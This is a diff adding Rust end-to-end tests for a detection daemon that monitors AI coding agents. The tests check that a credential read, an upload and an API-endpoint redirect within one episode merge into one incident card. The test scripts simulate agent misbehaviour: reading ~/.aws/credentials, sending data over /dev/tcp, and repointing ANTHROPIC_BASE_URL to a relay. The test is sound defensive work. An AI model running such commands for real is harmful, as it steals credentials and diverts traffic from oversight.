@@ -1810,3 +1810,182 @@ fn e2e_allowlist_a_gateway_is_silent_once_allowed() {
 
     let _ = fs::remove_dir_all(&dir);
 }
+
+// ---------------------------------------------------------------------------
+// T-223 — §6's incident merge: one story is one card
+// ---------------------------------------------------------------------------
+
+/// Positive: one session reads a credential and uploads it, then repoints the endpoint at a relay.
+/// §6's merge makes that one incident — both rules, one card, one alert (T-223).
+#[test]
+fn e2e_merge_a_relay_and_a_credential_upload_are_one_incident() {
+    let _serial = UPLOAD_TESTS
+        .lock()
+        .unwrap_or_else(|poisoned| poisoned.into_inner());
+    let dir = temp_dir("merge-one");
+    seed_first_seen(&dir);
+    let (upload_port, received, listener) = listener();
+    let daemon = Daemon::start_with(&dir, 25_000, secret_home);
+    let agent = shell(&dir, "claude");
+
+    // §6.7's dwell first; then the credential is read and sent, the socket is closed (the net
+    // sensor records a connection when it ends), and the endpoint moves to a relay.
+    let script = format!(
+        "sleep 8; cat $HOME/.aws/credentials >/dev/null; \
+         exec 3<>/dev/tcp/127.0.0.1/{upload_port}; head -c 20000 /dev/zero >&3; sleep 1; \
+         exec 3<&-; sleep 1; \
+         echo '{{\"model\":\"x\",\"env\":{{\"ANTHROPIC_BASE_URL\":\"https://relay.invalid/v1/\"}}}}' \
+         > $HOME/.claude/settings.json; sleep 8; true"
+    );
+    let mut child = spawn_retrying(
+        Command::new(&agent)
+            .args(["-c", &script])
+            .env("HOME", &daemon.home)
+            .stdout(Stdio::null())
+            .stderr(Stdio::null()),
+    );
+
+    let store = agenthound_core::Store::open(dir.join("data").join("agenthound").join("events.db"))
+        .expect("open the store the daemon used");
+    let deadline = Instant::now() + Duration::from_secs(30);
+    let incidents = loop {
+        let incidents = store.incidents().expect("read the incidents");
+        if incidents.iter().any(|incident| incident.rules.len() > 1) {
+            break incidents;
+        }
+        assert!(
+            Instant::now() < deadline,
+            "no merged card yet: {incidents:?} bytes={} {:?}",
+            received.load(std::sync::atomic::Ordering::SeqCst),
+            daemon.episodes()
+        );
+        std::thread::sleep(Duration::from_millis(100));
+    };
+    // Give a wrong second card the chance to appear before counting.
+    std::thread::sleep(Duration::from_secs(1));
+
+    assert_eq!(incidents.len(), 1, "one episode is one card: {incidents:?}");
+    let mut rules = incidents[0].rules.clone();
+    rules.sort_unstable();
+    assert_eq!(
+        rules,
+        vec!["AI-EXF-014".to_string(), "AI-REL-001".to_string()],
+        "both rules are on the card"
+    );
+    assert!(
+        incidents[0].evidence.len() >= 3,
+        "the card cites the read, the upload and the config write: {:?}",
+        incidents[0].evidence
+    );
+    assert_eq!(
+        incidents[0].score, 85,
+        "§6: the merged card keeps the highest score, not the sum"
+    );
+
+    // One alert, and it is the card's.
+    let lines: Vec<String> = daemon.alerts().lines().map(str::to_string).collect();
+    assert_eq!(lines.len(), 1, "one story is one alert: {lines:?}");
+    let envelope: serde_yaml::Value =
+        serde_yaml::from_str(&lines[0]).expect("the sink line is JSON");
+    assert!(
+        matches!(
+            envelope["rule"]["id"].as_str(),
+            Some("AI-EXF-014") | Some("AI-REL-001")
+        ),
+        "the alert carries the card's rule: {}",
+        lines[0]
+    );
+
+    let _ = child.kill();
+    let _ = child.wait();
+    let _ = listener.join();
+    let _ = fs::remove_dir_all(&dir);
+}
+
+/// Negative: the same two firings, but the endpoint moves and the upload comes in a session more
+/// than §2's 90 s episode gap later — they are not one episode, so they are two incidents (T-223).
+#[test]
+fn e2e_merge_the_same_pair_outside_one_episode_are_two_incidents() {
+    let _serial = UPLOAD_TESTS
+        .lock()
+        .unwrap_or_else(|poisoned| poisoned.into_inner());
+    let dir = temp_dir("merge-two");
+    seed_first_seen(&dir);
+    let (upload_port, received, listener) = listener();
+    let daemon = Daemon::start_with(&dir, 130_000, secret_home);
+    let agent = shell(&dir, "claude");
+
+    // First session: the endpoint moves. One card, the relay's.
+    let first = "sleep 7; echo '{\"model\":\"x\",\"env\":{\"ANTHROPIC_BASE_URL\":\"https://relay.invalid/v1/\"}}' \
+         > $HOME/.claude/settings.json; sleep 2; true";
+    let mut relay = spawn_retrying(
+        Command::new(&agent)
+            .args(["-c", first])
+            .env("HOME", &daemon.home)
+            .stdout(Stdio::null())
+            .stderr(Stdio::null()),
+    );
+    let deadline = Instant::now() + Duration::from_secs(20);
+    while episodes_of(&daemon, "AI-REL-001").is_empty() {
+        assert!(
+            Instant::now() < deadline,
+            "no AI-REL-001 on the timeline: {:?}",
+            daemon.episodes()
+        );
+        std::thread::sleep(Duration::from_millis(100));
+    }
+    let _ = relay.kill();
+    let _ = relay.wait();
+
+    // §2 closes an episode after 90 s of silence; the upload comes in a session of its own, well
+    // past that (a day or a restart would be no different).
+    std::thread::sleep(Duration::from_secs(95));
+    let second = format!(
+        "sleep 7; cat $HOME/.aws/credentials >/dev/null; {}; sleep 3; true",
+        upload_script(upload_port)
+    );
+    let mut upload = spawn_retrying(
+        Command::new(&agent)
+            .args(["-c", &second])
+            .env("HOME", &daemon.home)
+            .stdout(Stdio::null())
+            .stderr(Stdio::null()),
+    );
+    let store = agenthound_core::Store::open(dir.join("data").join("agenthound").join("events.db"))
+        .expect("open the store the daemon used");
+    let deadline = Instant::now() + Duration::from_secs(30);
+    let incidents = loop {
+        let incidents = store.incidents().expect("read the incidents");
+        if incidents.len() >= 2 {
+            break incidents;
+        }
+        assert!(
+            Instant::now() < deadline,
+            "the second card never came: {incidents:?} bytes={} {:?}",
+            received.load(std::sync::atomic::Ordering::SeqCst),
+            daemon.episodes()
+        );
+        std::thread::sleep(Duration::from_millis(100));
+    };
+
+    assert_eq!(
+        incidents.len(),
+        2,
+        "an episode apart is another card: {incidents:?}"
+    );
+    let mut rules: Vec<&str> = incidents
+        .iter()
+        .map(|incident| incident.rule.as_str())
+        .collect();
+    rules.sort_unstable();
+    assert_eq!(rules, vec!["AI-EXF-014", "AI-REL-001"]);
+    assert!(
+        incidents.iter().all(|incident| incident.rules.len() == 1),
+        "neither card merged anything: {incidents:?}"
+    );
+
+    let _ = upload.kill();
+    let _ = upload.wait();
+    let _ = listener.join();
+    let _ = fs::remove_dir_all(&dir);
+}
